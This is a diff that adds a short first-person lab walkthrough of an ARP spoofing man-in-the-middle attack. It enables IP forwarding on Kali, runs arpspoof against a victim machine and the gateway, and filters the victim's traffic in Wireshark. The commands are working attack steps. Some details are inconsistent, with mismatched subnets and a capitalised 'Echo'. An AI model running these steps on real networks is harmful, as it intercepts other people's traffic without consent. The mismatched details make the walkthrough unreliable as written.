@@ -1,0 +1,26 @@
+------------
+ EXAMPLE
+------------
+Kali Linux (OS) — 192.162.101.205 (IP Address) — Attacker
+Ubuntu Desktop (OS) — 192.168.101.186 (IP Address) — Victim
+Gateway/Router — 192.168.208.7 (IP Address) — Gateway
+
+✅ 1. Enable Packet Forwarding on Kali
+Echo 1 > /proc/sys/net/ipv4/ip_forward
+✅ 2. Launch ARP Spoofing with arpspoof
+
+I used arpspoof from the dsniff package:
+
+sudo arpspoof -i eth0 -t 192.168.101.186 192.168.208.7
+
+👉 This tells the victim that Kali is the router.
+
+sudo arpspoof -i eth0 -t 192.168.208.7 192.168.101.186
+
+At this point, all communication was flowing through my kali machine.
+✅ 3. Start Packet Capture in Wireshark
+
+I opened Wireshark on Kali and filtered traffic using:
+
+ip.addr == 192.168.101.186
+
